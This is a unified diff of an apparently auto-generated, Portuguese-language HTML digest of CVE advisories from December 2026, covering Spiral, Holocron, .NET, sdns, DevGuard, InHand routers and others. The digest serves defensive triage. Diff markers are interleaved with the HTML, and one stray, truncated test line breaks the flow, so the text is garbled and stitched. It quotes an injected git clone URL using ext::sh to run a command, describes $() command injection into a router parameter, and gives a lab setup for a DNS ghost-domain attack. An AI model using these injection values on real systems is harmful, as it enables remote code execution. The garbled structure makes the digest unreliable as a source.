-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63631 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77402' rel='noopener noreferrer'>CVE-2026-77402 — Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write</a></h3><p><b>Publicação:</b> 10/12/2026 21:27</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 9.8</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
+CASE 2  bearer token + kubeflow-userid header   -&gt; HTTP 403   (denied, sp</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63631 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77402' rel='noopener noreferrer'>CVE-2026-77402 — Spiral Framework: Session id path traversal in spiral/session leading to arbitrary file write</a></h3><p><b>Publicação:</b> 10/12/2026 21:27</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 9.8</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
 
 The HTTP session component takes the session id straight from the client-supplied `sid` cookie. The id validator `Session::validID()` was inert because it compared the result of `preg_match()` with `!== false`: `preg_match()` returns `1` on match, `0` on no match and `false` only on an engine error, so the allowlist accepted **every** string, including one containing path separators and `..` segments.
 
@@ -289,16 +513,13 @@ Fixed in https://github.com/spiral/framework/pull/1291:
 
 ## Workarounds
 
-If you cannot upgrade immediately, set `session.use_strict_mode=1` in PHP so the runtime refuses to adopt an externally supplied session id.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77402 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-141126' rel='noopener noreferrer'>CVE-2026-141126 — CVE-2026-141126</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 9.5</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> In Eclipse Hono versions 2.0.0 through 2.7.0, the JDBC based Device Registry does not enforce authentication for its HTTP based Device Registry Management API even when authentication is required by configuration. The registry does not install an authentication handler for the management endpoint. A remote attacker with network access to the endpoint can invoke management operations without credentials, potentially reading, modifying, or deleting tenant, device registration, and credential data and disrupting device connectivity.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-141126 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://gitlab.eclipse.org/security/cve-assignment/-/work_items/674' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://gitlab.eclipse.org/security/vulnerability-reports/-/work_items/552' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81512' rel='noopener noreferrer'>CVE-2026-81512 — Holocron: Remote code execution via git ext:: transport in a crafted webhook clone URL (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.7</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
+If you cannot upgrade immediately, set `session.use_strict_mode=1` in PHP so the runtime refuses to adopt an externally supplied session id.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77402 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81512' rel='noopener noreferrer'>CVE-2026-81512 — Holocron: Remote code execution via git ext:: transport in a crafted webhook clone URL (holocron-sync --webhook)</a></h3><p><b>Publicação:</b> 10/12/2026 21:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.7</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Impact
 
 The webhook listener passes the push event&#x27;s repository.clone_url unsanitized into git clone (sync_one_repo → _ensure_local_mirror in src/holocron/mirror.py). Because the value is not restricted to an http(s) URL, a clone_url using git&#x27;s ext:: transport — e.g. ext::sh -c &quot;id&quot; — causes git to execute an arbitrary command on the host. In affected versions the Docker image also runs as root, so this is code execution as root inside the container. (A leading - in the value additionally allows git argument injection.)
 
 ## Patches
 
-Fixed in 1.4.1: clone_url must use an http(s) scheme, enforced at the single sync chokepoint (is_safe_clone_url in sync_one_repo), rejecting ext::, file://, ssh://, and option-like values. The container also now runs as a non-root user.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81512 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133301' rel='noopener noreferrer'>CVE-2026-133301 — Microsoft Security Advisory CVE-2026-133301 - .NET Security Feature Bypass Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:17</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+Fixed in 1.4.1: clone_url must use an http(s) scheme, enforced at the single sync chokepoint (is_safe_clone_url in sync_one_repo), rejecting ext::, file://, ssh://, and option-like values. The container also now runs as a non-root user.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81512 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133301' rel='noopener noreferrer'>CVE-2026-133301 — Microsoft Security Advisory CVE-2026-133301 - .NET Security Feature Bypass Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:17</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.9</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.
 
@@ -363,8 +584,7 @@ Install the applicable runtime or update each independently referenced package t
 
 If you have found a potential security issue in a supported version of .NET, please report it to the Microsoft Security Response Center (MSRC) via the [MSRC Researcher Portal](https://msrc.microsoft.com/report/vulnerability/new). Further information can be found in the MSRC [Report an Issue FAQ](https://www.microsoft.com/msrc/faqs-report-an-issue).
 
-Security reports made through MSRC may qualify for the Microsof</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133301 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133291' rel='noopener noreferrer'>CVE-2026-133291 — Microsoft Security Advisory CVE-2026-133291 - ASP.NET Core Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 20:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.3</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+Security reports made through MSRC may qualify for the Microsof</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133301 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133291' rel='noopener noreferrer'>CVE-2026-133291 — Microsoft Security Advisory CVE-2026-133291 - ASP.NET Core Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 20:31</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 5.3</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.
 
@@ -418,63 +638,108 @@ Package | Affected version | Patched version
 [Microsoft.AspNetCore.App.Runtime.linux-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm64) | = 11.0.0 | 11.0.1
 [Microsoft.AspNetCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm) | = 11.0.0 | 11.0.1
 [Microsoft.AspNetCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packag</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133291 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133296' rel='noopener noreferrer'>CVE-2026-133296 — Microsoft Security Advisory CVE-2026-133296 - ASP.NET Core Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 16:15</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 3.7</p><p><b>Severidade:</b> LOW</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packag</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133291 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85997' rel='noopener noreferrer'>CVE-2026-85997 — sdns: Ghost-domain attack with prefetch after parent delegation withdrawal</a></h3><p><b>Publicação:</b> 11/12/2026 14:54</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
 
-Microsoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.
+There appears to be a ghost-domain behavior in SDNS when cache prefetch is enabled.
 
-Kestrel request-body minimum data rate enforcement for HTTP/2 and HTTP/3 can be evaded by slow streams on a connection, allowing a denial of service.
+In a local Docker lab, after the parent zone had already withdrawn the delegation for `loop.ghostzone.` and was returning `NXDOMAIN` for descendants, SDNS still refreshed the former child-side `NS` RRset from the old child authoritative server and continued returning positive answers below the withdrawn child.
 
-## Announcement
+The key observation is that the refresh/prefetch path did not go back to the parent authority to confirm that `loop.ghostzone.` was still delegated. Instead, SDNS reused the cached nameserver information for `loop.ghostzone.` and sent the refresh query to the former child server.
 
-Announcement for this issue can be found at https://github.com/dotnet/announcements/issues/540
+Generative AI tools were used for lab automation and report drafting, but the behavior was manually verified in a Docker lab before writing this issue.
 
-## CVSS Details
+## Tested version
 
-- **Version:** 3.1
-- **Severity:** Low
-- **Score:** 3.7 (base score)
-- **Vector:** `CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L/E:U/RL:O/RC:C`
-- **Weakness:** CWE-400 (Uncontrolled Resource Consumption)
+```text
+sdns v1.7.2
+go version: go1.26.5
+platform: linux/arm64
+```
 
-## Affected Platforms
+The GitHub release/tag checked during the test was:
 
-- **Platforms:** Windows, Linux, macOS
-- **Architectures:** All
+```text
+tag: v1.7.2
+commit: 5c33725d7cf8d01a30465fd0db63bf1dbba5f326
+release: https://github.com/semihalev/sdns/releases/tag/v1.7.2
+```
 
-## &lt;a name=&quot;affected-packages&quot;&gt;&lt;/a&gt;Affected Packages
+## Preconditions and assumptions
 
-The tables list affected version ranges and fixed package versions. Runtime and standalone deliveries are listed separately.
+This report is based on a controlled resolver lab, not an Internet-wide claim about all deployments.
 
-### .NET 10.0 - affected runtime packages
+The confirmed reproduction used these conditions:
 
-Package | Affected version | Patched version
---- | --- | ---
-[Microsoft.AspNetCore.App.Runtime.win-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-arm64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.win-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-x64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.win-x86](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-x86) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-x64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.linux-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-x64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.osx-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.osx-arm64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
-[Microsoft.AspNetCore.App.Runtime.osx-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.osx-x64) | &gt;= 10.0.0, &lt;= 10.0.15 | 10.0.16
+- SDNS is acting as a recursive resolver with caching enabled.
+- `prefetch` is enabled.
+- DNSSEC validation is disabled for the synthetic test namespace.
+- QNAME minimization is disabled in the lab (`qname_min_level = 0`).
+- The former child authoritative server remains reachable after the parent withdraws the delegation.
+- The former child can delay `NS` responses so that refresh timing crosses the prior lease boundary.
+- The lab uses synthetic root, parent, and child authorities inside one Docker network.
 
-### .NET 11.0 - affected runtime packages
+The attacker model in this lab is not spoofing-only. The attacker controls the former child authoritative server and can cause/observe recursive queries. The parent withdrawal behavior is simulated by the lab parent authority.
 
-Package | Affected version | Patched version
---- | --- | ---
-[Microsoft.AspNetCore.App.Runtime.win-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-arm64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.win-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-x64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.win-x86](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.win-x86) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.Ap</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133296 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><h2 style='color:#52627a'>P4 — ACOMPANHAMENTO</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63480' rel='noopener noreferrer'>CVE-2026-63480 — DevGuard: Path traversal in in-toto supply-chain link upload allows authenticated project members to write arbitrary files on the DevGuard server</a></h3><p><b>Publicação:</b> 10/12/2026 21:20</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 8.8</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+## Impact
+
+The impact is namespace inconsistency after delegation withdrawal:
+
+- The parent zone has withdrawn the child delegation.
+- The parent returns `NXDOMAIN` for names below the removed child.
+- SDNS continues to return positive answers below the removed child.
+- SDNS refreshes the old `loop.ghostzone. NS` RRset from the former child authority.
+
+In the verified run:
+
+```json
+{
+  &quot;sdns_version&quot;: &quot;sdns v1.7.2\ngo version: go1.26.5\nplatform: linux/arm64&quot;,
+  &quot;prefetch_percent&quot;: 25,
+  &quot;prefetch_metric_delta&quot;: 2.0,
+  &quot;withdraw_after&quot;: 5.0,
+  &quot;child_ns_ttl&quot;: 12,
+  &quot;child_a_ttl&quot;: 12,
+  &quot;refreshes&quot;: 2,
+  &quot;ghost_events&quot;: 1,
+  &quot;ghost_seen&quot;: true,
+  &quot;parent_nxdomain_seen&quot;: true,
+  &quot;first_ghost_at&quot;: 24.673,
+  &quot;success&quot;: true
+}
+```
+
+This is not a resource-exhaustion report. The issue is stale continued resolution below a no-longer-delegated child zone.
+
+## Lab topology
+
+The Docker lab has four containers on a private bridge network:
+
+```text
+root     synthetic root authority              10.58.0.10:53
+parent   authority for ghostzone.              10.58.0.11:53
+child    former child authority                10.58.0.12:53
+repro    SDNS recursive resolver + test script 10.58.0.13:53
+```
+
+Authoritative behavior:
+
+- The root delegates `ghostzone.` to `ns.ghostzone.` at `10.58.0.11`.
+- Before withdrawal, the parent delegates `loop.ghostzone.` to `ns.loop.ghostzone.` at `10.58.0.12` with TTL `4`.
+- After `WITHDRAW_AFTER=5.0` seconds, the parent returns `NXDOMAIN` for descendants below `loop.ghostzone.`.
+- The child continues to answer:
+  - `loop.ghostzone. NS` with TTL `12`
+  - `ns.loop.ghostzone. A` as `10.58.0.12`
+  - `www.loop.ghostzone. A` as `192.0.2.55` with TTL `12`
+- The child deliberately delays some `loop.ghostzone. NS` responses to make the prefetch/refresh race deterministic.
+
+## SDNS configuration used
+
+The exact SDNS config generated by the harness was:
+
+```toml
+version = &quot;1.7.0&quot;
+directory = &quot;/artifacts/sdns-run&quot;
+</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Validar aplicabilidade, exposição e versões; programar correção conforme orientação oficial.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85997 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><h2 style='color:#52627a'>P4 — ACOMPANHAMENTO</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63480' rel='noopener noreferrer'>CVE-2026-63480 — DevGuard: Path traversal in in-toto supply-chain link upload allows authenticated project members to write arbitrary files on the DevGuard server</a></h3><p><b>Publicação:</b> 10/12/2026 21:20</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 8.8</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
  
 The in-toto supply-chain attestation endpoint accepts a free-form `filename` field that is stored verbatim and later used to write files to disk without sanitization, enabling any authenticated project member to write attacker-controlled bytes to an arbitrary path writable by the DevGuard process.
  
@@ -533,14 +798,7 @@ if filename == &quot;&quot; || filename == &quot;.&quot; {
 }
 ```
 ### Credits
-- Thai Son Dinh from VinSOC Labs (R&amp;D)</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63480 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-142340' rel='noopener noreferrer'>CVE-2026-142340 — CVE-2026-142340</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 8.6</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> InHand Networks IR302 prior to 3.5.120 and IR305 and IR315 prior to 1.0.130 contain an OS command injection vulnerability in the Portal configuration function that allows authenticated attackers with configuration privileges to execute arbitrary commands as root. Attackers can place $() command substitution in the portal_splash_url parameter, which passes the server-side text validation and is written unquoted into a shell configuration file that is sourced as root when the portal service restarts.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-142340 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://www.inhand.com/wp-content/uploads/2026/12/InHand-PSA-2026-12A_EN.pdf' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://www.vulncheck.com/advisories/inhand-networks-ir302-ir305-ir315-authenticated-command-injection-via-portal-splash-url' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-143855' rel='noopener noreferrer'>CVE-2026-143855 — CVE-2026-143855</a></h3><p><b>Publicação:</b> 10/12/2026 11:18</p><p><b>Fonte(s):</b> NVD</p><p><b>CVSS:</b> 8.2</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> Inefficient Algorithmic Complexity vulnerability in dashbitco nimble_csv allows an attacker to exhaust CPU via a CSV row with many quoted fields.
-
-The row parser that NimbleCSV.define/2 generates in lib/nimble_csv.ex appends each quoted field to the row under construction with ++, which copies the whole row every time. A row with K quoted fields therefore takes O(K²) time: a 240 KB row of 80,000 empty quoted fields takes about 15 seconds to parse, while the same number of unquoted fields takes milliseconds. parse_string/2, parse_stream/2 and parse_enumerable/2 share the row builder, and no option limits the number of fields per row or the line length.
-
